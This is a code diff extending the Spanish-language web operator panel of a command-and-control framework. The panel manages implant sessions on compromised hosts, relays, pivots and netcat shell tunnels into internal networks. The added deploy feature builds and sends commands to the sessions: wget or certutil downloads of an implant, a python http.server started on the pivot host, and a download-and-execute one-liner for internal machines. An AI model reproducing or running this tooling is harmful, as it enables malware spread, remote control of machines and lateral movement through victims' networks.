+  <div id="deploy-box">
+    <h3>📡 SERVE IMPLANT LOCALMENTE</h3>
+    <p class="deploy-desc">
+      Copia el implant a /tmp en esta máquina (pivot) y levanta un servidor HTTP.
+      Las máquinas internas sin acceso al C2 podrán descargarlo desde el pivot.
+    </p>
+    <div class="build-row">
+      <div class="build-field">
+        <label>Implant a servir</label>
+        <select id="deploy-build-sel" onchange="updateDeployCmds()"></select>
+      </div>
+      <div class="build-field" style="max-width:120px">
+        <label>Puerto HTTP</label>
+        <input id="deploy-port" type="text" value="8888" oninput="updateDeployCmds()" style="max-width:100px">
+      </div>
+    </div>
+    <div id="deploy-cmds"></div>
+    <div class="deploy-btns">
+      <button onclick="closeDeployModal()">Cancelar</button>
+      <button class="send-btn" onclick="sendDeployCommands()">↑ Enviar a sesión</button>
+    </div>
+  </div>
+</div>
+
+<!-- NC Chain modal -->
+<div id="nc-modal">
+  <div id="nc-box">
+    <h3>🔗 NC CHAIN — Netcat Portable & File Transfer</h3>
+    <p class="nc-desc">
+      Descarga nc portátil al servidor C2 y úsalo para transferir archivos o crear tunnels
+      a través de la cadena <strong>C2 → Comprometido → Interno</strong>.
+    </p>
+
+    <!-- Tabs -->
+    <div class="nc-tabs">
+      <div class="nc-tab active" onclick="ncSwitchTab('setup')">⚙ Setup NC</div>
+      <div class="nc-tab" onclick="ncSwitchTab('transfer')">📦 File Transfer</div>
+      <div class="nc-tab" onclick="ncSwitchTab('tunnel')">🔀 Shell Tunnel</div>
+    </div>
+
+    <!-- ── Tab: Setup NC ── -->
+    <div id="nc-panel-setup" class="nc-panel active">
+      <div class="nc-step">
+        <div class="nc-step-title">
+          <span class="step-num">1</span> Copiar nc al servidor C2 (Ubuntu)
+          <span class="step-target">→ disponible en /tools/</span>
+        </div>
+        <p style="font-size:11px;color:var(--text-dim);margin-bottom:8px">
+          Copia <code>ncat</code> del sistema Ubuntu al directorio tools/ del C2 para que las
+          máquinas comprometidas puedan descargarlo.
+        </p>
+        <button class="nc-btns setup-btn" style="font-size:11px;padding:5px 14px;cursor:pointer;border-radius:2px;background:#002a0a;color:var(--green);border:1px solid var(--green-dim)"
+          onclick="runNcSetup()">⬇ Setup NC en C2</button>
+        <div id="nc-setup-status"></div>
+      </div>
+      <div id="nc-tools-list" style="margin-top:10px"></div>
+      <div class="nc-note" style="margin-top:10px">
+        Para <strong>Windows ncat.exe</strong>: descarga desde <a href="https://nmap.org/download" style="color:var(--cyan)">nmap.org/download</a>
+        y copia el archivo <code>ncat.exe</code> al directorio <code>tools/</code> del proyecto.
+        Luego haz click en Setup NC de nuevo para verificar.
+      </div>
+    </div>
+
+    <!-- ── Tab: File Transfer ── -->
+    <div id="nc-panel-transfer" class="nc-panel">
+      <div class="nc-form-row">
+        <div class="nc-field">
+          <label>Archivo a transferir</label>
+          <select id="nc-file-sel" onchange="renderNcTransfer()">
+            <option value="">-- Selecciona --</option>
+          </select>
+        </div>
+        <div class="nc-field">
+          <label>OS comprometido</label>
+          <select id="nc-comp-os" onchange="renderNcTransfer()">
+            <option value="linux">Linux</option>
+            <option value="windows">Windows</option>
+          </select>
+        </div>
+      </div>
+      <div class="nc-form-row">
+        <div class="nc-field">
+          <label>IP máquina interna</label>
+          <input id="nc-int-ip" type="text" placeholder="192.168.1.50" oninput="renderNcTransfer()">
+        </div>
+        <div class="nc-field">
+          <label>OS máquina interna</label>
+          <select id="nc-int-os" onchange="renderNcTransfer()">
+            <option value="linux">Linux</option>
+            <option value="windows">Windows</option>
+          </select>
+        </div>
+        <div class="nc-field" style="max-width:90px">
+          <label>Puerto recv</label>
+          <input id="nc-recv-port" type="text" value="9999" oninput="renderNcTransfer()">
+        </div>
+      </div>
+      <div id="nc-transfer-cmds"></div>
+    </div>
+
+    <!-- ── Tab: Shell Tunnel ── -->
+    <div id="nc-panel-tunnel" class="nc-panel">
+      <div class="nc-form-row">
+        <div class="nc-field">
+          <label>IP comprometido</label>
+          <input id="nc-tun-comp-ip" type="text" placeholder="10.0.0.5" oninput="renderNcTunnel()">
+        </div>
+        <div class="nc-field">
+          <label>OS comprometido</label>
+          <select id="nc-tun-comp-os" onchange="renderNcTunnel()">
+            <option value="linux">Linux</option>
+            <option value="windows">Windows</option>
+          </select>
+        </div>
+      </div>
+      <div class="nc-form-row">
+        <div class="nc-field">
+          <label>IP máquina interna</label>
+          <input id="nc-tun-int-ip" type="text" placeholder="192.168.1.50" oninput="renderNcTunnel()">
+        </div>
+        <div class="nc-field">
+          <label>OS máquina interna</label>
+          <select id="nc-tun-int-os" onchange="renderNcTunnel()">
+            <option value="linux">Linux</option>
+            <option value="windows">Windows</option>
+          </select>
+        </div>
+      </div>
+      <div class="nc-form-row">
+        <div class="nc-field" style="max-width:110px">
+          <label>Puerto relay</label>
+          <input id="nc-tun-relay-port" type="text" value="4444" oninput="renderNcTunnel()">
+        </div>
+        <div class="nc-field" style="max-width:110px">
+          <label>Puerto escucha</label>
+          <input id="nc-tun-listen-port" type="text" value="5555" oninput="renderNcTunnel()">
+        </div>
+      </div>
+      <div id="nc-tunnel-cmds"></div>
+    </div>
+
+    <div class="nc-btns">
+      <button onclick="closeNcModal()">Cerrar</button>
+    </div>
   </div>
 </div>
 
@@ -369,41 +560,52 @@ body {
 // ─────────────────────────────────────────
 // State
 // ─────────────────────────────────────────
-let sessions   = {};   // id → session obj
-let tasks      = {};   // task_id → task obj
-let activeId   = null;
-let ws         = null;
-let cmdHistory = [];
-let histIdx    = -1;
+let sessions        = {};
+let tasks           = {};
+let activeId        = null;
+let ws              = null;
+let cmdHistory      = [];   // fallback (not used when tabs active)
+let histIdx         = -1;
+let topoActive      = false;
+let pivotTargetId   = null;
+let sessionTabState = {};   // { [sessionId]: { tabs: [...], activeTabId } }
+let _tabSeq         = 2;    // counter for new tab IDs (first tab is always "main")
+let _deploySessionId = null;
 
-const C2_BASE  = `${location.protocol}//${location.host}`;
-const WS_URL   = `ws://${location.host}/ws`;
+const C2_BASE = `${location.protocol}//${location.host}`;
+const WS_URL  = `ws://${location.host}/ws`;
 
 // ─────────────────────────────────────────
 // DOM refs
 // ─────────────────────────────────────────
-const $sessionList   = document.getElementById('sessions-list');
-const $output        = document.getElementById('output');
-const $cmdInput      = document.getElementById('cmd-input');
-const $cmdSend       = document.getElementById('cmd-send');
-const $trackerList   = document.getElementById('tracker-list');
-const $activeDot     = document.getElementById('active-dot');
-const $activeLabel   = document.getElementById('active-label');
-const $trackerLabel  = document.getElementById('tracker-filter-label');
-const $statTotal     = document.getElementById('stat-total');
-const $statOnline    = document.getElementById('stat-online');
-const $statPending   = document.getElementById('stat-pending');
-const $wsDot         = document.getElementById('ws-dot');
-const $wsLabel       = document.getElementById('ws-label');
+const $sessionList  = document.getElementById('sessions-list');
+const $output       = document.getElementById('output');
+const $cmdInput     = document.getElementById('cmd-input');
+const $cmdSend      = document.getElementById('cmd-send');
+const $trackerList  = document.getElementById('tracker-list');
+const $activeDot    = document.getElementById('active-dot');
+const $activeLabel  = document.getElementById('active-label');
+const $sessionActs  = document.getElementById('session-actions');
+const $trackerLabel = document.getElementById('tracker-label');
+const $statTotal    = document.getElementById('stat-total');
+const $statOnline   = document.getElementById('stat-online');
+const $statPending  = document.getElementById('stat-pending');
+const $wsDot        = document.getElementById('ws-dot');
+const $wsLabel      = document.getElementById('ws-label');
+const $tabBar       = document.getElementById('tab-bar');
 
 // ─────────────────────────────────────────
 // API
 // ─────────────────────────────────────────
-async function api(method, path, body) {
-  const opts = { method, headers: { 'Content-Type': 'application/json' } };
+async function api(method, path, body, extraHeaders) {
+  const opts = { method, headers: { 'Content-Type': 'application/json', ...extraHeaders } };
   if (body) opts.body = JSON.stringify(body);
   const r = await fetch(C2_BASE + path, opts);
-  if (!r.ok) throw new Error(`HTTP ${r.status}`);
+  if (!r.ok) {
+    const err = new Error(`HTTP ${r.status}`);
+    err.status = r.status;
+    throw err;
+  }
   return r.json();
 }
 
@@ -413,31 +615,15 @@ async function api(method, path, body) {
 function connectWS() {
   setWsStatus('yellow', 'Connecting...');
   ws = new WebSocket(WS_URL);
-
-  ws.onopen = () => {
-    setWsStatus('green', 'Connected');
-  };
-
-  ws.onmessage = e => {
-    const msg = JSON.parse(e.data);
-    handleEvent(msg.event, msg.data);
-  };
-
-  ws.onclose = () => {
-    setWsStatus('red', 'Disconnected — retrying...');
-    setTimeout(connectWS, 3000);
-  };
-
-  ws.onerror = () => ws.close();
+  ws.onopen    = () => setWsStatus('green', 'Connected');
+  ws.onmessage = e => { const m = JSON.parse(e.data); handleEvent(m.event, m.data); };
+  ws.onclose   = () => { setWsStatus('red', 'Disconnected — retrying...'); setTimeout(connectWS, 3000); };
+  ws.onerror   = () => ws.close();
 }
-
-function setWsStatus(color, label) {
-  $wsDot.className = `dot ${color}`;
-  $wsLabel.textContent = label;
-}
+function setWsStatus(color, label) { $wsDot.className=`dot ${color}`; $wsLabel.textContent=label; }
 
 // ─────────────────────────────────────────
-// Event handlers
+// Events
 // ─────────────────────────────────────────
 function handleEvent(event, data) {
   switch (event) {
@@ -445,52 +631,89 @@ function handleEvent(event, data) {
       sessions[data.id] = data;
       renderSessions();
       appendOutput(`<div class="output-info">[+] New session: ${data.hostname} (${data.user}@${data.ip})</div>`);
-      loadStats();
+      loadStats(); if (topoActive) drawTopology();
       break;
-
     case 'session_heartbeat':
       if (sessions[data.session_id]) {
         sessions[data.session_id].last_heartbeat = data.ts;
         sessions[data.session_id].status = 'online';
-        renderSessions();
-        updateActiveTitle();
-        loadStats();
+        renderSessions(); updateActiveTitle(); loadStats();
       }
       break;
-
     case 'session_offline':
       if (sessions[data.session_id]) {
         sessions[data.session_id].status = 'offline';
-        renderSessions();
-        updateActiveTitle();
-        loadStats();
+        renderSessions(); updateActiveTitle(); loadStats();
         if (data.session_id === activeId)
           appendOutput(`<div class="output-info">[-] Session went offline.</div>`);
+        if (topoActive) drawTopology();
       }
       break;
-
+    case 'session_update':
+      sessions[data.id] = data;
+      renderSessions(); updateActiveTitle();
+      if (topoActive) drawTopology();
+      break;
+    case 'session_deleted':
+      delete sessions[data.session_id];
+      delete sessionTabState[data.session_id];
+      Object.keys(tasks).forEach(k => { if (tasks[k].session_id === data.session_id) delete tasks[k]; });
+      if (activeId === data.session_id) {
+        activeId = null;
+        $output.innerHTML = '<div class="output-info">Session deleted.</div>';
+        $tabBar.classList.remove('visible');
+        $tabBar.innerHTML = '';
+        $cmdInput.disabled = true; $cmdSend.disabled = true;
+        $cmdInput.placeholder = 'Select a session to send commands...';
+        $sessionActs.innerHTML = '';
+        $activeDot.style.display = 'none';
+        $activeLabel.textContent = '— Select a session —';
+        $trackerLabel.textContent = 'no session';
+      }
+      renderSessions(); renderTracker(); loadStats();
+      if (topoActive) drawTopology();
+      break;
     case 'task_new':
       tasks[data.id] = data;
-      renderTracker();
-      loadStats();
+      renderTracker(); loadStats();
       break;
-
-    case 'task_update':
+    case 'task_update': {
       tasks[data.id] = data;
-      renderTracker();
-      loadStats();
-      if (data.session_id === activeId && data.status === 'completed') {
-        const out = data.output ? `<div class="output-result">${escHtml(data.output)}</div>` : '';
-        const err = data.error  ? `<div class="output-error">[stderr] ${escHtml(data.error)}</div>` : '';
-        if (out || err) {
-          appendOutput(out + err);
+      renderTracker(); loadStats();
+      const tabId = data.tab_id || 'main';
+      const sid   = data.session_id;
+
+      // Update stored CWD for the tab
+      if (data.result_cwd) {
+        const st = sessionTabState[sid];
+        if (st) {
+          const tab = st.tabs.find(t => t.id === tabId);
+          if (tab) {
+            tab.cwd = data.result_cwd;
+            if (sid === activeId) renderTabBar(sid);
+          }
         }
       }
-      if (data.session_id === activeId && data.status === 'error') {
-        const err = data.error || 'Unknown error';
-        appendOutput(`<div class="output-error">[!] ${escHtml(err)}</div>`);
+
+      // Remove kill button once task is terminal
+      const killEl = document.getElementById(`kill-${data.id}`);
+      if (killEl) killEl.remove();
+
+      // Route output to the correct tab
+      const pieces = [];
+      if (data.status === 'completed') {
+        const isRelay = data.output && data.output.startsWith('Relay active');
+        if (isRelay) pieces.push(`<div class="output-relay">⚡ ${escHtml(data.output)}</div>`);
+        else if (data.output) pieces.push(`<div class="output-result">${escHtml(stripAnsi(data.output))}</div>`);
+        if (data.error) pieces.push(`<div class="output-error">[stderr] ${escHtml(data.error)}</div>`);
+      } else if (data.status === 'error') {
+        pieces.push(`<div class="output-error">[!] ${escHtml(data.error || 'error')}</div>`);
+      } else if (data.status === 'cancelled') {
+        pieces.push(`<div class="output-error" style="color:var(--yellow)">⛔ Tarea cancelada por operador</div>`);
       }
+      pieces.forEach(p => appendToTab(sid, tabId, p));
       break;
+    }
   }
 }
 
@@ -503,33 +726,108 @@ function renderSessions() {
 
   $sessionList.innerHTML = list.map(s => {
     const isActive = s.id === activeId;
-    const statusClass = `status-${s.status}`;
-    const osBadgeClass = s.os.toLowerCase().includes('linux')   ? 'badge-linux'
-                       : s.os.toLowerCase().includes('windows') ? 'badge-windows'
-                       : 'badge-unknown';
-    const osLabel = s.os.toLowerCase().includes('linux')   ? 'LINUX'
-                  : s.os.toLowerCase().includes('windows') ? 'WIN'
-                  : 'UNK';
-    const pendingCount = Object.values(tasks)
-      .filter(t => t.session_id === s.id && t.status === 'pending').length;
-    const badge = pendingCount > 0
-      ? `<span style="color:var(--yellow);font-size:9px;margin-left:4px">[${pendingCount}⏳]</span>`
+    const osBadge  = s.os.toLowerCase().includes('linux')   ? 'badge-linux'
+                   : s.os.toLowerCase().includes('windows') ? 'badge-windows'
+                   : 'badge-unknown';
+    const osLabel  = s.os.toLowerCase().includes('linux')   ? 'LINUX'
+                   : s.os.toLowerCase().includes('windows') ? 'WIN' : '???';
+    const isRelay = Object.values(sessions).some(x => x.pivot_id === s.id);
+    const relayTag = isRelay ? `<span style="color:var(--cyan);font-size:9px;margin-left:4px">[RELAY]</span>` : '';
+    const pivotedTag = s.pivot_id
+      ? `<div class="session-meta" style="color:var(--cyan)">↪ via ${escHtml(sessions[s.pivot_id]?.hostname||s.pivot_id.slice(0,8))}</div>`
       : '';
-    const ago = timeAgo(s.last_heartbeat);
-
-    return `<div class="session-item${isActive ? ' active' : ''}" onclick="selectSession('${s.id}')">
+    const pending = Object.values(tasks).filter(t => t.session_id === s.id && t.status === 'pending').length;
+    const pendingTag = pending > 0 ? `<span style="color:var(--yellow);font-size:9px"> [${pending}⏳]</span>` : '';
+    return `<div class="session-item${isActive?' active':''}" onclick="selectSession('${s.id}')">
       <div class="session-hostname">
-        <span class="status-dot ${statusClass}"></span>${escHtml(s.hostname)}${badge}
+        <span class="status-dot status-${s.status}"></span>${escHtml(s.hostname)}${relayTag}${pendingTag}
       </div>
       <div class="session-meta">${escHtml(s.user)}@${escHtml(s.ip)} · ${escHtml(s.architecture)}</div>
-      <div class="session-meta">${ago}</div>
-      <span class="session-os-badge ${osBadgeClass}">${osLabel}</span>
+      ${pivotedTag}
+      <div class="session-meta">${timeAgo(s.last_heartbeat)}</div>
+      <span class="session-os-badge ${osBadge}">${osLabel}</span>
+      <button class="btn-del" onclick="event.stopPropagation();confirmDelete('${s.id}')" title="Delete session">×</button>
     </div>`;
   }).join('');
 
-  // update total/online stats
   $statTotal.textContent  = list.length;
   $statOnline.textContent = list.filter(s => s.status === 'online').length;
+}
+
+// ─────────────────────────────────────────
+// Shell tabs
+// ─────────────────────────────────────────
+function getOrCreateTabState(sid) {
+  if (!sessionTabState[sid]) {
+    sessionTabState[sid] = {
+      tabs: [{ id: 'main', name: 'shell-1', outputs: [], history: [], histIdx: -1, cwd: '' }],
+      activeTabId: 'main'
+    };
+  }
+  return sessionTabState[sid];
+}
+
+function getActiveTab(sid) {
+  if (!sid) return null;
+  const st = sessionTabState[sid];
+  if (!st) return null;
+  return st.tabs.find(t => t.id === st.activeTabId) || st.tabs[0];
+}
+
+function renderTabBar(sid) {
+  if (!sid) { $tabBar.classList.remove('visible'); return; }
+  const st = getOrCreateTabState(sid);
+  $tabBar.classList.add('visible');
+  const tabsHtml = st.tabs.map(tab => {
+    const isActive = tab.id === st.activeTabId;
+    const closeBtn = st.tabs.length > 1
+      ? `<span class="tab-x" onclick="event.stopPropagation();closeTab('${sid}','${tab.id}')">×</span>`
+      : '';
+    return `<div class="shell-tab${isActive?' active':''}" onclick="switchTab('${sid}','${tab.id}')">
+      ${escHtml(tab.name)}${closeBtn}</div>`;
+  }).join('');
+  const activeTab = getActiveTab(sid);
+  const cwdBadge = activeTab && activeTab.cwd
+    ? `<span class="tab-cwd-badge" title="${escHtml(activeTab.cwd)}">${escHtml(activeTab.cwd)}</span>`
+    : '';
+  $tabBar.innerHTML = tabsHtml +
+    `<button class="tab-new" onclick="addTab('${sid}')" title="Nueva terminal">+</button>` +
+    cwdBadge;
+}
+
+function switchTab(sid, tabId) {
+  const st = sessionTabState[sid];
+  if (!st) return;
+  st.activeTabId = tabId;
+  const tab = st.tabs.find(t => t.id === tabId);
+  if (tab) {
+    $output.innerHTML = tab.outputs.join('');
+    $output.scrollTop = $output.scrollHeight;
+  }
+  renderTabBar(sid);
+}
+
+function addTab(sid) {
+  const st = getOrCreateTabState(sid);
+  const tabId = 'tab-' + (_tabSeq++);
+  const name  = 'shell-' + (st.tabs.length + 1);
+  st.tabs.push({ id: tabId, name, outputs: [], history: [], histIdx: -1, cwd: '' });
+  switchTab(sid, tabId);
+}
+
+function closeTab(sid, tabId) {
+  const st = sessionTabState[sid];
+  if (!st || st.tabs.length <= 1) return;
+  const idx = st.tabs.findIndex(t => t.id === tabId);
+  if (idx < 0) return;
+  st.tabs.splice(idx, 1);
+  if (st.activeTabId === tabId) {
+    const newActive = st.tabs[Math.max(0, idx - 1)];
+    st.activeTabId = newActive.id;
+    $output.innerHTML = newActive.outputs.join('');
+    $output.scrollTop = $output.scrollHeight;
+  }
+  renderTabBar(sid);
 }
 
 // ─────────────────────────────────────────
@@ -539,26 +837,48 @@ async function selectSession(id) {
   activeId = id;
   renderSessions();
   updateActiveTitle();
-  $output.innerHTML = '';
-  $cmdInput.disabled = false;
-  $cmdSend.disabled  = false;
+  $cmdInput.disabled = false; $cmdSend.disabled = false;
   $cmdInput.placeholder = 'Enter command...';
-  $cmdInput.focus();
 
-  // Load history
-  try {
-    const history = await api('GET', `/api/sessions/${id}/history`);
-    history.reverse().forEach(t => {
-      appendOutput(`<div class="output-cmd">${escHtml(t.command)}</div>`);
-      if (t.output) appendOutput(`<div class="output-result">${escHtml(t.output)}</div>`);
-      if (t.error)  appendOutput(`<div class="output-error">[stderr] ${escHtml(t.error)}</div>`);
-      if (t.status === 'pending')
-        appendOutput(`<div class="output-info">[pending...]</div>`);
-    });
-  } catch(e) {
-    appendOutput(`<div class="output-error">[!] Could not load history</div>`);
+  const st = getOrCreateTabState(id);
+  const activeTab = getActiveTab(id);
+
+  // Show active tab output
+  $output.innerHTML = activeTab ? activeTab.outputs.join('') : '';
+  renderTabBar(id);
+
+  // Load history only on first visit (empty tab)
+  if (!activeTab || activeTab.outputs.length === 0) {
+    try {
+      const history = await api('GET', `/api/sessions/${id}/history`);
+      history.reverse().forEach(t => {
+        // Find or create the tab for this task
+        const tid = t.tab_id || 'main';
+        let tabObj = st.tabs.find(x => x.id === tid);
+        if (!tabObj) {
+          tabObj = { id: tid, name: 'shell-' + (st.tabs.length + 1), outputs: [], history: [], histIdx: -1, cwd: '' };
+          st.tabs.push(tabObj);
+        }
+        tabObj.outputs.push(`<div class="output-cmd">${escHtml(t.command)}</div>`);
+        if (t.output && t.output.startsWith('Relay active'))
+          tabObj.outputs.push(`<div class="output-relay">⚡ ${escHtml(t.output)}</div>`);
+        else if (t.output)
+          tabObj.outputs.push(`<div class="output-result">${escHtml(stripAnsi(t.output))}</div>`);
+        if (t.error) tabObj.outputs.push(`<div class="output-error">[stderr] ${escHtml(t.error)}</div>`);
+        if (t.status === 'pending') tabObj.outputs.push(`<div class="output-info">[pending...]</div>`);
+        if (t.result_cwd) tabObj.cwd = t.result_cwd;
+      });
+      // Re-render with loaded history
+      const cur = getActiveTab(id);
+      $output.innerHTML = cur ? cur.outputs.join('') : '';
+      $output.scrollTop = $output.scrollHeight;
+      renderTabBar(id);
+    } catch(e) { appendOutput(`<div class="output-error">[!] Could not load history</div>`); }
+  } else {
+    $output.scrollTop = $output.scrollHeight;
   }
 
+  $cmdInput.focus();
   $trackerLabel.textContent = sessions[id]?.hostname || id;
   renderTracker();
 }
@@ -567,34 +887,198 @@ function updateActiveTitle() {
   if (!activeId || !sessions[activeId]) return;
   const s = sessions[activeId];
   $activeDot.style.display = '';
-  $activeDot.className = `dot ${s.status === 'online' ? 'green' : s.status === 'pivoted' ? '' : 'red'}`;
-  if (s.status === 'pivoted') $activeDot.style.background = 'var(--cyan)';
-  $activeLabel.textContent =
-    `${s.hostname} — ${s.user}@${s.ip} — ${s.os} ${s.architecture} [${s.status.toUpperCase()}]`;
+  $activeDot.className = 'dot';
+  if (s.status === 'online')        { $activeDot.classList.add('green'); }
+  else if (s.status === 'pivoted')  { $activeDot.classList.add('cyan'); }
+  else                              { $activeDot.style.background='#444'; }
+  $activeLabel.textContent = `${s.hostname} — ${s.user}@${s.ip} — ${s.os} [${s.status.toUpperCase()}]`;
+
+  const isOnline = s.status === 'online' || s.status === 'pivoted';
+  $sessionActs.innerHTML = isOnline
+    ? `<button class="action-btn relay" onclick="sendRelayCmd('${s.id}')">⚡ Start Relay</button>
+       <button class="action-btn deploy" onclick="openDeployModal('${s.id}')">📡 Deploy</button>
+       <button class="action-btn pivot-set" onclick="openPivotModal('${s.id}')">↪ Set Pivot</button>`
+    : `<button class="action-btn pivot-set" onclick="openPivotModal('${s.id}')">↪ Set Pivot</button>`;
 }
 
 // ─────────────────────────────────────────
-// Render task tracker
+// Delete session
+// ─────────────────────────────────────────
+function confirmDelete(id) {
+  const s = sessions[id];
+  if (!confirm(`Delete session "${s?.hostname || id}"?\nThis will remove all task history.`)) return;
+  api('DELETE', `/api/sessions/${id}`).catch(e => alert('Delete failed: ' + e.message));
+}
+
+// ─────────────────────────────────────────
+// Relay command
+// ─────────────────────────────────────────
+function sendRelayCmd(id) {
+  const port = prompt('Port to open for relay on target machine:\n(e.g. 9090 — other implants will connect to TARGET_IP:PORT)', '9090');
+  if (!port || !/^\d+$/.test(port)) return;
+  const tab = getActiveTab(id);
+  const tabId = tab ? tab.id : 'main';
+  api('POST', `/api/sessions/${id}/command`, { command: `__relay__:${port}`, tab_id: tabId })
+    .then(() => appendToTab(id, tabId, `<div class="output-info">⚡ Relay command sent → :${port}</div>`))
+    .catch(e => appendToTab(id, tabId, `<div class="output-error">[!] Failed: ${e.message}</div>`));
+}
+
+// ─────────────────────────────────────────
+// Pivot modal
+// ─────────────────────────────────────────
+function openPivotModal(id) {
+  pivotTargetId = id;
+  const sel = document.getElementById('pivot-select');
+  sel.innerHTML = '<option value="">— Direct connection (no pivot) —</option>';
+  Object.values(sessions)
+    .filter(s => s.id !== id)
+    .forEach(s => {
+      const opt = document.createElement('option');
+      opt.value = s.id;
+      opt.textContent = `${s.hostname} (${s.ip}) [${s.status}]`;
+      if (sessions[id]?.pivot_id === s.id) opt.selected = true;
+      sel.appendChild(opt);
+    });
+  document.getElementById('pivot-modal').classList.add('active');
+}
+function closePivotModal() {
+  document.getElementById('pivot-modal').classList.remove('active');
+  pivotTargetId = null;
+}
+async function confirmPivot() {
+  const pivot_id = document.getElementById('pivot-select').value || null;
+  closePivotModal();
+  if (!pivotTargetId) return;
+  try {
+    await api('POST', `/api/sessions/${pivotTargetId}/set-pivot`, { pivot_id });
+  } catch(e) { alert('Failed to set pivot: ' + e.message); }
+}
+
+// ─────────────────────────────────────────
+// Deploy modal (serve implant from pivot)
+// ─────────────────────────────────────────
+async function openDeployModal(sid) {
+  _deploySessionId = sid;
+  document.getElementById('deploy-modal').classList.add('active');
+
+  const sel = document.getElementById('deploy-build-sel');
+  sel.innerHTML = '<option value="">-- Cargando... --</option>';
+  try {
+    const builds = await api('GET', '/api/builds');
+    sel.innerHTML = builds.length
+      ? builds.map(b => `<option value="${b.filename}">${b.filename} (${b.size_mb} MB)</option>`).join('')
+      : '<option value="">No hay binarios — usa BUILD primero</option>';
+  } catch(_) { sel.innerHTML = '<option value="">Error al cargar builds</option>'; }
+
+  updateDeployCmds();
+}
+
+function closeDeployModal() {
+  document.getElementById('deploy-modal').classList.remove('active');
+  _deploySessionId = null;
+}
+
+function updateDeployCmds() {
+  const filename = document.getElementById('deploy-build-sel').value;
+  const port     = document.getElementById('deploy-port').value || '8888';
+  const cmdsDiv  = document.getElementById('deploy-cmds');
+  if (!filename || !_deploySessionId) { cmdsDiv.innerHTML = ''; return; }
+
+  const session  = sessions[_deploySessionId];
+  const pivotIP  = session ? session.ip : 'PIVOT_IP';
+  const dlUrl    = `${location.origin}/files/${filename}`;
+  const isWin    = filename.includes('windows');
+
+  if (isWin) {
+    const s1 = `certutil -urlcache -f ${dlUrl} %TEMP%\\implant_srv.exe`;
+    const internal = `certutil -urlcache -f http://${pivotIP}:${port}/implant_srv.exe C:\\Users\\Public\\implant.exe && C:\\Users\\Public\\implant.exe`;
+    cmdsDiv.innerHTML = `
+      <div class="deploy-step">
+        <div class="deploy-step-title">Paso 1 — Descargar al pivot (%TEMP%)</div>
+        <div class="deploy-cmd-block" onclick="copyText(this.textContent)">${escHtml(s1)}</div>
+      </div>
+      <div class="deploy-step">
+        <div class="deploy-step-title">Paso 2 — Python HTTP Server no disponible en Windows fácilmente (usa HFS o similar)</div>
+      </div>
+      <div class="deploy-step" style="border-color:#0a3a1a">
+        <div class="deploy-step-title" style="color:var(--green)">Máquina interna → ejecutar (CMD)</div>
+        <div class="deploy-cmd-block" onclick="copyText(this.textContent)">${escHtml(internal)}</div>
+      </div>`;
+  } else {
+    const s1 = `wget ${dlUrl} -O /tmp/implant_srv && chmod +x /tmp/implant_srv`;
+    const s2 = `cd /tmp && nohup python3 -m http.server ${port} 2>/dev/null &`;
+    const internal = `wget http://${pivotIP}:${port}/implant_srv -O /tmp/implant && chmod +x /tmp/implant && /tmp/implant`;
+    cmdsDiv.innerHTML = `
+      <div class="deploy-step">
+        <div class="deploy-step-title">Paso 1 — Descargar al pivot (/tmp)</div>
+        <div class="deploy-cmd-block" onclick="copyText(this.textContent)">${escHtml(s1)}</div>
+      </div>
+      <div class="deploy-step">
+        <div class="deploy-step-title">Paso 2 — Levantar servidor HTTP en /tmp</div>
+        <div class="deploy-cmd-block" onclick="copyText(this.textContent)">${escHtml(s2)}</div>
+      </div>
+      <div class="deploy-step" style="border-color:#0a3a1a">
+        <div class="deploy-step-title" style="color:var(--green)">Máquina interna → ejecutar (sin internet)</div>
+        <div class="deploy-cmd-block" onclick="copyText(this.textContent)">${escHtml(internal)}</div>
+      </div>`;
+  }
+}
+
+async function sendDeployCommands() {
+  const filename = document.getElementById('deploy-build-sel').value;
+  const port     = document.getElementById('deploy-port').value || '8888';
+  if (!filename || !_deploySessionId) return;
+
+  const dlUrl = `${location.origin}/files/${filename}`;
+  const isWin = filename.includes('windows');
+  const tab   = getActiveTab(_deploySessionId);
+  const tabId = tab ? tab.id : 'main';
+
+  const cmds = isWin
+    ? [`certutil -urlcache -f ${dlUrl} %TEMP%\\implant_srv.exe`]
+    : [
+        `wget ${dlUrl} -O /tmp/implant_srv && chmod +x /tmp/implant_srv`,
+        `cd /tmp && nohup python3 -m http.server ${port} 2>/dev/null &`,
+      ];
+
+  closeDeployModal();
+
+  for (const cmd of cmds) {
+    appendToTab(_deploySessionId, tabId, `<div class="output-cmd">${escHtml(cmd)}</div>`);
+    try {
+      await api('POST', `/api/sessions/${_deploySessionId}/command`, { command: cmd, tab_id: tabId });
+    } catch(e) {
+      appendToTab(_deploySessionId, tabId, `<div class="output-error">[!] ${escHtml(e.message)}</div>`);
+    }
+    await new Promise(r => setTimeout(r, 400));
+  }
+
+  const session   = sessions[_deploySessionId];
+  const pivotIP   = session ? session.ip : 'PIVOT_IP';
+  const finalCmd  = isWin
+    ? `certutil -urlcache -f http://${pivotIP}:${port}/implant_srv.exe C:\\Users\\Public\\implant.exe && C:\\Users\\Public\\implant.exe`
+    : `wget http://${pivotIP}:${port}/implant_srv -O /tmp/implant && chmod +x /tmp/implant && /tmp/implant`;
+  appendToTab(_deploySessionId, tabId,
+    `<div class="output-info">📡 Servidor listo en :${port}. Comando para máquina interna:<br><code style="color:var(--green)">${escHtml(finalCmd)}</code></div>`);
+}
+
+// ─────────────────────────────────────────
+// Task tracker
 // ─────────────────────────────────────────
 function renderTracker() {
   const myTasks = Object.values(tasks)
     .filter(t => !activeId || t.session_id === activeId)
-    .sort((a,b) => b.sent_at.localeCompare(a.sent_at))
-    .slice(0, 50);
-
-  const icons = { pending:'⏳', in_progress:'⚡', completed:'✅', error:'❌' };
-
+    .sort((a,b) => b.sent_at.localeCompare(a.sent_at)).slice(0, 50);
+  const icons = { pending:'⏳', in_progress:'⚡', completed:'✅', error:'❌', cancelled:'⛔' };
   $trackerList.innerHTML = myTasks.map(t =>
     `<div class="task-row">
-      <span class="task-status-icon">${icons[t.status] || '?'}</span>
+      <span class="task-status-icon">${icons[t.status]||'?'}</span>
       <span class="task-cmd">${escHtml(t.command)}</span>
       <span class="task-badge tb-${t.status}">${t.status}</span>
       <span class="task-time">${timeAgo(t.sent_at)}</span>
     </div>`
   ).join('');
-
-  $statPending.textContent = Object.values(tasks)
-    .filter(t => t.status === 'pending').length;
+  $statPending.textContent = Object.values(tasks).filter(t => t.status==='pending').length;
 }
 
 // ─────────────────────────────────────────
@@ -604,58 +1088,234 @@ async function sendCommand() {
   const cmd = $cmdInput.value.trim();
   if (!cmd || !activeId) return;
 
-  cmdHistory.unshift(cmd);
-  histIdx = -1;
-  $cmdInput.value = '';
